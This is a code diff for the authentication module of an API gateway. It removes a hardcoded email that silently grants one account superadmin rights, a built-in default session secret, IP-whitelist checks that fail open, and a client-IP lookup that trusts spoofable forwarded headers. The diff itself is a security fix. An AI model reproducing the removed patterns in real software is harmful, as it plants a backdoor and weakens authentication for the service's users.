@@ -1,14 +1,16 @@
+import { requireSecret } from "./secrets";
+import { isIP } from "node:net";
 /**
  * 认证与授权 (EdgeOne Pages + Blob)
  *  - 面向浏览器/后台：Cookie 会话（HMAC 签名）+ 基于角色的访问控制
  *  - 面向 API 调用方：Bearer sk-gw-* API Key（哈希查库）+ IP 白名单 + 模型白名单 + 可选签名校验
  *  - 管理接口强制二次验证（step-up，10 分钟有效期）
  */
-import type { HandlerCtx, AuthedKey, RateLimits } from "./types";
+import type { HandlerCtx, AuthedKey } from "./types";
 import { ApiError, ErrorCode } from "./errors";
-import { hmacHex, sha256Hex, timingSafeEqualHex } from "./crypto";
+import { hmacHex, timingSafeEqualHex } from "./crypto";
 import { getSettings } from "./settings";
-import { getSession, getUserById, getApiKeyByHash, touchApiKeyUsage, updateUser, syncUserVipStatus, deleteSession } from "./storage/db";
+import { getSession, getUserById, updateUser, syncUserVipStatus, deleteSession } from "./storage/db";
 
 export type SessionUser = {
   id: string;
@@ -45,7 +47,7 @@ export async function getSessionUser(c: HandlerCtx): Promise<SessionUser | null>
   if (!m) return null;
   const [sid, sig] = m[1]!.split(".");
   if (!sid || !sig) return null;
-  const secret = String(c.env.SESSION_SECRET || "edgerelay-default-session-secret-32b");
+  const secret = requireSecret(c.env, "SESSION_SECRET");
   const expect = await hmacHex(secret, `sid:${sid}`);
   if (!(await timingSafeEqualHex(sig, expect))) return null;
 
@@ -61,14 +63,8 @@ export async function getSessionUser(c: HandlerCtx): Promise<SessionUser | null>
     return null;
   }
 
-  // 创始人账号无条件锁定为 superadmin；普通用户与 VIP 依据余额是否大于 0 自动升降级
   let currentRole = user.role;
-  if (user.email.toLowerCase() === "hackerxiaow@gmail.com") {
-    currentRole = "superadmin";
-    if (user.role !== "superadmin") {
-      updateUser(c.env, user.id, { role: "superadmin" }).catch(() => {});
-    }
-  } else if (currentRole === "user" || currentRole === "vip") {
+  if (currentRole === "user" || currentRole === "vip") {
     currentRole = (await syncUserVipStatus(c.env, user.id)) as SessionUser["role"];
   }
 
@@ -129,73 +125,17 @@ export async function requireAdminStepUp(c: HandlerCtx, providedPassword?: strin
 /* ---------- API Key 认证 ---------- */
 
 export async function authenticateApiKey(c: HandlerCtx): Promise<AuthedKey> {
-  const auth = c.req.header("authorization") ?? "";
-  const m = auth.match(/^Bearer\s+(sk-gw-\S+)$/i);
-  if (!m) throw new ApiError(401, ErrorCode.AUTH_REQUIRED, "缺少 Bearer API Key");
-  const plaintext = m[1]!;
-  const hash = await sha256Hex(plaintext);
-  const now = Math.floor(Date.now() / 1000);
-
-  const row = await getApiKeyByHash(c.env, hash);
-  if (!row) throw new ApiError(401, ErrorCode.AUTH_INVALID, "API Key 无效");
-  if (row.status === "revoked") throw new ApiError(401, ErrorCode.KEY_REVOKED, "API Key 已撤销");
-  if (row.expiresAt && row.expiresAt < now) throw new ApiError(401, ErrorCode.KEY_EXPIRED, "API Key 已过期");
-  if (row.quotaUsd !== null && row.quotaUsd !== undefined && row.spentUsd >= row.quotaUsd) {
-    throw new ApiError(429, ErrorCode.KEY_QUOTA_EXCEEDED, "该 API Key 额度已用尽");
-  }
-
-  const ip = clientIp(c.req);
-  if (row.ipWhitelist) {
-    try {
-      const list = JSON.parse(row.ipWhitelist) as string[];
-      if (list.length && !list.includes(ip)) {
-        throw new ApiError(403, ErrorCode.FORBIDDEN, `来源 IP ${ip} 不在白名单内`);
-      }
-    } catch {}
-  }
-
-  // 记录最后使用时间：内存即时生效，落库节流合并（原实现每个请求读+写整条 Key）
-  touchApiKeyUsage(c.env, row.id, { lastUsedAt: now });
-
-  const settings = await getSettings(c.env);
-  const limits: RateLimits = {
-    rpm: settings.defaultRpm,
-    tpm: settings.defaultTpm,
-    concurrency: 10,
+  const { authenticateSkGwKey } = await import("./api-auth");
+  const { row, limits } = await authenticateSkGwKey(c);
+  const owner = await getUserById(c.env, row.userId);
+  if (!owner || owner.status !== "active") throw new ApiError(403, ErrorCode.FORBIDDEN, "账户不可用");
+  const list = (s?: string | null) => {
+    if (!s) return null;
+    const value = JSON.parse(s);
+    if (!Array.isArray(value) || !value.every(v => typeof v === "string")) throw new ApiError(403, ErrorCode.FORBIDDEN, "白名单配置无效");
+    return value as string[];
   };
-
-  let modelWhitelist: string[] | null = null;
-  if (row.modelWhitelist) {
-    try {
-      modelWhitelist = JSON.parse(row.modelWhitelist);
-    } catch {}
-  }
-
-  let ipWhitelist: string[] | null = null;
-  if (row.ipWhitelist) {
-    try {
-      ipWhitelist = JSON.parse(row.ipWhitelist);
-    } catch {}
-  }
-
-  const user = await getUserById(c.env, row.userId);
-  let userRole = (user?.role as AuthedKey["userRole"]) || "user";
-  if (user?.email?.toLowerCase() === "hackerxiaow@gmail.com") {
-    userRole = "superadmin";
-  } else if (userRole === "user" || userRole === "vip") {
-    userRole = (await syncUserVipStatus(c.env, row.userId)) as AuthedKey["userRole"];
-  }
-
-  return {
-    keyId: row.id,
-    userId: row.userId,
-    userRole,
-    orgId: row.orgId || null,
-    requiresSigning: !!row.requiresSigning,
-    ipWhitelist,
-    modelWhitelist,
-    limits,
-  };
+  return { keyId: row.id, userId: row.userId, userRole: owner.role, orgId: row.orgId || null, requiresSigning: !!row.requiresSigning, ipWhitelist: list(row.ipWhitelist), modelWhitelist: list(row.modelWhitelist), limits };
 }
 
 export function billingScope(userId: string, orgId?: string | null): string {
@@ -203,10 +143,7 @@ export function billingScope(userId: string, orgId?: string | null): string {
 }
 
 export function clientIp(req: HandlerCtx["req"]): string {
-  return (
-    req.header("cf-connecting-ip") ||
-    req.header("x-forwarded-for")?.split(",")[0]?.trim() ||
-    req.header("x-real-ip") ||
-    "127.0.0.1"
-  );
+  // EdgeOne replaces EO-Connecting-IP at ingress; client-supplied forwarding chains are not an identity.
+  const ip = (req.header("eo-connecting-ip") || "").trim();
+  return isIP(ip) ? ip : "unknown";
 }
